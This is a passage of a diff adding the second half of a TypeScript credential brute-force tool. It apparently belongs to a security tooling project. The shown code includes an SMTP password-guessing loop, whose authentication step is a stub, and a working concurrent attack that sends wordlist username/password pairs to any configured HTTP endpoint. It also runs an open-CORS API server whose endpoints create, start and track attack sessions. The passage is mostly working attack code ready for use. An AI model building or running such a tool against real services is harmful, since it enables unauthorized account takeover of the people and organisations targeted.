+   721→   721→      passwords.slice(0, 30).map(pass => ({ user, pass }))
+   722→   722→    );
+   723→   723→
+   724→   724→    session.progress.totalCombinations = allCombos.length;
+   725→   725→
+   726→   726→    for (const combo of allCombos) {
+   727→   727→      if (session.status !== 'running') break;
+   728→   728→      if (stopOnSuccess && session.successfulCredentials.length > 0) break;
+   729→   729→
+   730→   730→      const startTime = Date.now();
+   731→   731→      
+   732→   732→      try {
+   733→   733→        // Simulated SMTP AUTH attempt
+   734→   734→        const result = await this.simulateSMTPAuth(target, port!, combo.user, combo.pass);
+   735→   735→        
+   736→   736→        session.lastAttempt = {
+   737→   737→          username: combo.user,
+   738→   738→          password: combo.pass,
+   739→   739→          success: result.success,
+   740→   740→          timestamp: new Date(),
+   741→   741→          responseTime: Date.now() - startTime,
+   742→   742→          error: result.error
+   743→   743→        };
+   744→   744→
+   745→   745→        session.attempts++;
+   746→   746→        session.progress.tested++;
+   747→   747→        session.progress.percentage = Math.round((session.progress.tested / session.progress.totalCombinations) * 10000) / 100;
+   748→   748→
+   749→   749→        if (result.success) {
+   750→   750→          session.successfulCredentials.push({ username: combo.user, password: combo.pass });
+   751→   751→        }
+   752→   752→      } catch (error) {
+   753→   753→        session.attempts++;
+   754→   754→        session.progress.tested++;
+   755→   755→        session.lastAttempt = {
+   756→   756→          username: combo.user,
+   757→   757→          password: combo.pass,
+   758→   758→          success: false,
+   759→   759→          timestamp: new Date(),
+   760→   760→          responseTime: Date.now() - startTime,
+   761→   761→          error: error instanceof Error ? error.message : 'Unknown error'
+   762→   762→        };
+   763→   763→      }
+   764→   764→
+   765→   765→      if (delay > 0) await this.sleep(delay);
+   766→   766→    }
+   767→   767→  }
+   768→   768→
+   769→   769→  /**
+   770→   770→   * Simulates SMTP authentication (placeholder)
+   771→   771→   */
+   772→   772→  private async simulateSMTPAuth(
+   773→   773→    host: string, 
+   774→   774→    port: number, 
+   775→   775→    username: string, 
+   776→   776→    password: string
+   777→   777→  ): Promise<{ success: boolean; error?: string }> {
+   778→   778→    // In a real implementation, you would:
+   779→   779→    // 1. Connect to SMTP server
+   780→   780→    // 2. Send EHLO
+   781→   781→    // 3. Send AUTH LOGIN or AUTH PLAIN
+   782→   782→    // 4. Provide base64-encoded credentials
+   783→   783→    // 5. Check response (235 = authenticated)
+   784→   784→    
+   785→   785→    await this.sleep(50);
+   786→   786→    
+   787→   787→    return { 
+   788→   788→      success: false, 
+   789→   789→      error: 'SMTP module requires SMTP client library for full functionality' 
+   790→   790→    };
+   791→   791→  }
+   792→   792→
+   793→   793→  /**
+   794→   794→   * Attacks custom HTTP endpoints
+   795→   795→   */
+   796→   796→  private async attackCustom(session: SessionData): Promise<void> {
+   797→   797→    const endpointConfig = session.config.customEndpoint;
+   798→   798→    if (!endpointConfig) {
+   799→   799→      throw new Error('Custom endpoint configuration required');
+   800→   800→    }
+   801→   801→
+   802→   802→    const { threads = 5, delay = 100, stopOnSuccess = true } = session.config;
+   803→   803→    const usernames = session.config.usernames || DEFAULT_USERNAMES;
+   804→   804→    const passwords = session.config.passwords || DEFAULT_PASSWORDS;
+   805→   805→
+   806→   806→    const allCombos = usernames.flatMap(user => 
+   807→   807→      passwords.map(pass => ({ user, pass }))
+   808→   808→    );
+   809→   809→
+   810→   810→    for (let i = 0; i < allCombos.length; i += threads) {
+   811→   811→      if (session.status !== 'running') break;
+   812→   812→      if (stopOnSuccess && session.successfulCredentials.length > 0) break;
+   813→   813→
+   814→   814→      const batch = allCombos.slice(i, i + threads);
+   815→   815→
+   816→   816→      await Promise.all(batch.map(async (combo) => {
+   817→   817→        if (session.status !== 'running') return;
+   818→   818→        if (stopOnSuccess && session.successfulCredentials.length > 0) return;
+   819→   819→
+   820→   820→        const startTime = Date.now();
+   821→   821→
+   822→   822→        try {
+   823→   823→          let body: string | undefined;
+   824→   824→          if (endpointConfig.bodyTemplate) {
+   825→   825→            body = endpointConfig.bodyTemplate
+   826→   826→              .replace('{username}', combo.user)
+   827→   827→              .replace('{password}', combo.pass)
+   828→   828→              .replace('{user}', combo.user)
+   829→   829→              .replace('{pass}', combo.pass);
+   830→   830→          }
+   831→   831→
+   832→   832→          const response = await fetch(endpointConfig.url, {
+   833→   833→            method: endpointConfig.method,
+   834→   834→            headers: {
+   835→   835→              'Content-Type': 'application/json',
+   836→   836→              'User-Agent': 'SecurityAuditTool/1.0',
+   837→   837→              ...(endpointConfig.headers || {})
+   838→   838→            },
+   839→   839→            body,
+   840→   840→            signal: AbortSignal.timeout(10000)
+   841→   841→          });
+   842→   842→
+   843→   843→          const responseText = await response.text();
+   844→   844→          const responseTime = Date.now() - startTime;
+   845→   845→
+   846→   846→          const success = endpointConfig.successCondition(response.status, responseText);
+   847→   847→
+   848→   848→          session.lastAttempt = {
+   849→   849→            username: combo.user,
+   850→   850→            password: combo.pass,
+   851→   851→            success,
+   852→   852→            timestamp: new Date(),
+   853→   853→            responseTime
+   854→   854→          };
+   855→   855→
+   856→   856→          session.attempts++;
+   857→   857→          session.progress.tested++;
+   858→   858→          session.progress.percentage = Math.round((session.progress.tested / session.progress.totalCombinations) * 10000) / 100;
+   859→   859→
+   860→   860→          if (success) {
+   861→   861→            session.successfulCredentials.push({ username: combo.user, password: combo.pass });
+   862→   862→          }
+   863→   863→        } catch (error) {
+   864→   864→          session.attempts++;
+   865→   865→          session.progress.tested++;
+   866→   866→          session.lastAttempt = {
+   867→   867→            username: combo.user,
+   868→   868→            password: combo.pass,
+   869→   869→            success: false,
+   870→   870→            timestamp: new Date(),
+   871→   871→            responseTime: Date.now() - startTime,
+   872→   872→            error: error instanceof Error ? error.message : 'Unknown error'
+   873→   873→          };
+   874→   874→        }
+   875→   875→
+   876→   876→        if (delay > 0) await this.sleep(delay);
+   877→   877→      }));
+   878→   878→    }
+   879→   879→  }
+   880→   880→
+   881→   881→  // =========================================================================
+   882→   882→  // Utility Methods
+   883→   883→  // =========================================================================
+   884→   884→
+   885→   885→  /**
+   886→   886→   * Generates a unique session ID
+   887→   887→   */
+   888→   888→  private generateSessionId(): string {
+   889→   889→    return `bf_${Date.now()}_${Math.random().toString(36).substring(2, 10)}`;
+   890→   890→  }
+   891→   891→
+   892→   892→  /**
+   893→   893→   * Sleep utility for delays
+   894→   894→   */
+   895→   895→  private sleep(ms: number): Promise<void> {
+   896→   896→    return new Promise(resolve => setTimeout(resolve, ms));
+   897→   897→  }
+   898→   898→
+   899→   899→  /**
+   900→   900→   * Gets available wordlist info
+   901→   901→   */
+   902→   902→  getWordlistInfo(): ApiResponse {
+   903→   903→    return {
+   904→   904→      success: true,
+   905→   905→      data: {
+   906→   906→        defaultUsernames: {
+   907→   907→          count: DEFAULT_USERNAMES.length,
+   908→   908→          sample: DEFAULT_USERNAMES.slice(0, 10),
+   909→   909→          fullList: DEFAULT_USERNAMES
+   910→   910→        },
+   911→   911→        defaultPasswords: {
+   912→   912→          count: DEFAULT_PASSWORDS.length,
+   913→   913→          sample: DEFAULT_PASSWORDS.slice(0, 20),
+   914→   914→          fullList: DEFAULT_PASSWORDS
+   915→   915→        },
+   916→   916→        supportedServices: [
+   917→   917→          'http-basic',
+   918→   918→          'http-form',
+   919→   919→          'ftp',
+   920→   920→          'smtp',
+   921→   921→          'custom'
+   922→   922→        ]
+   923→   923→      },
+   924→   924→      timestamp: new Date()
+   925→   925→    };
+   926→   926→  }
+   927→   927→}
+   928→   928→
+   929→   929→// ============================================================================
+   930→   930→// HTTP API Server
+   931→   931→// ============================================================================
+   932→   932→
+   933→   933→const engine = new BruteForceEngine();
+   934→   934→
+   935→   935→const server = createServer(async (req: IncomingMessage, res: ServerResponse) => {
+   936→   936→  // CORS headers
+   937→   937→  res.setHeader('Access-Control-Allow-Origin', '*');
+   938→   938→  res.setHeader('Access-Control-Allow-Methods', 'GET, POST, DELETE, OPTIONS');
+   939→   939→  res.setHeader('Access-Control-Allow-Headers', 'Content-Type');
+   940→   940→
+   941→   941→  if (req.method === 'OPTIONS') {
+   942→   942→    res.writeHead(204);
+   943→   943→    res.end();
+   944→   944→    return;
+   945→   945→  }
+   946→   946→
+   947→   947→  // Parse request
+   948→   948→  const url = new URL(req.url || '/', `http://localhost:${PORT}`);
+   949→   949→  const path = url.pathname;
+   950→   950→  
+   951→   951→  // Read body for POST requests
+   952→   952→  let body = '';
+   953→   953→  if (req.method === 'POST') {
+   954→   954→    body = await new Promise<string>((resolve) => {
+   955→   955→      req.on('data', chunk => resolve(body + chunk.toString()));
+   956→   956→      req.on('end', () => resolve(body));
+   957→   957→    });
+   958→   958→  }
+   959→   959→
+   960→   960→  try {
+   961→   961→    // Route handling
+   962→   962→    let response: ApiResponse;
+   963→   963→
+   964→   964→    switch (`${req.method} ${path}`) {
+   965→   965→      // Health check
+   966→   966→      case 'GET /health':
+   967→   967→        response = { success: true, data: { status: 'ok', service: 'brute-forcer' }, timestamp: new Date() };
+   968→   968→        break;
+   969→   969→
+   970→   970→      // Get wordlist info
+   971→   971→      case 'GET /api/wordlists':
+   972→   972→        response = engine.getWordlistInfo();
+   973→   973→        break;
+   974→   974→
+   975→   975→      // Create session
+   976→   976→      case 'POST /api/sessions': {
+   977→   977→        const config: BruteForceConfig = JSON.parse(body);
+   978→   978→        response = engine.createSession(config);
+   979→   979→        break;
+   980→   980→      }
+   981→   981→
+   982→   982→      // Start session
+   983→   983→      case 'POST /api/sessions/start': {
+   984→   984→        const { sessionId } = JSON.parse(body);
+   985→   985→        response = await engine.startSession(sessionId);
+   986→   986→        break;
+   987→   987→      }
+   988→   988→
+   989→   989→      // Stop session
+   990→   990→      case 'POST /api/sessions/stop': {
+   991→   991→        const { sessionId } = JSON.parse(body);
+   992→   992→        response = engine.stopSession(sessionId);
+   993→   993→        break;
+   994→   994→      }
+   995→   995→
+   996→   996→      // Get session status
+   997→   997→      case 'GET /api/sessions/status': {
+   998→   998→        const sessionId = url.searchParams.get('sessionId') || '';
+   999→   999→        response = engine.getSessionStatus(sessionId);
+  1000→  1000→        break;
+  1001→  1001→      }
+  1002→  1002→
+  1003→  1003→      // List all sessions
+  1004→  1004→      case 'GET /api/sessions':
+  1005→  1005→        response = engine.listSessions();
+  1006→  1006→        break;
+  1007→  1007→
+  1008→  1008→      // Delete session
+  1009→  1009→      case 'DELETE /api/sessions': {
+  1010→  1010→        const { sessionId } = JSON.parse(body);
+  1011→  1011→        response = engine.deleteSession(sessionId);
+  1012→  1012→        break;
+  1013→  1013→      }
+  1014→  1014→
+  1015→  1015→      default:
+  1016→  1016→        response = { success: false, error: 'Not found', timestamp: new Date() };
+  1017→  1017→        res.writeHead(404);
+  1018→  1018→        res.end(JSON.stringify(response));
+  1019→  1019→        return;
+  1020→  1020→    }
+  1021→  1021→
+  1022→  1022→    res.writeHead(200, { 'Content-Type': 'application/json' });
+  1023→  1023→    res.end(JSON.stringify(response));
+  1024→  1024→  } catch (error) {
+  1025→  1025→    const errorResponse: ApiResponse = {
+  1026→  1026→      success: false,
+  1027→  1027→      error: error instanceof Error ? error.message : 'Internal server error',
+  1028→  1028→      timestamp: new Date()
+  1029→  1029→    };
+  1030→  1030→    res.writeHead(500, { 'Content-Type': 'application/json' });
+  1031→  1031→    res.end(JSON.stringify(errorResponse));
+  1032→  1032→  }
+  1033→  1033→});
+  1034→  1034→
+  1035→  1035→const PORT = 3050;
+  1036→  1036→
+  1037→  1037→server.listen(PORT, () => {
+  1038→  1038→  console.log(`[Brute Force Engine] Running on port ${PORT}`);
+  1039→  1039→  console.log(`[Brute Force Engine] Endpoints:`);
+  1040→  1040→  console.log(`  GET  /health           - Health check`);
+  1041→  1041→  console.log(`  GET  /api/wordlists     - Get built-in wordlists`);
+  1042→  1042→  console.log(`  POST /api/sessions      - Create new session`);
+  1043→  1043→  console.log(`  POST /api/sessions/start - Start attack`);
+  1044→  1044→  console.log(`  POST /api/sessions/stop  - Stop attack`);
+  1045→  1045→  console.log(`  GET  /api/sessions/status?sessionId=X - Get status`);
+  1046→  1046→  console.log(`  GET  /api/sessions     - List all sessions`);
+  1047→  1047→  console.log(`  DELETE /api/sessions   - Delete session`);
+  1048→  1048→});
+  1049→  1049→
+  1050→  1050→export default server;
+  1051→  1051→
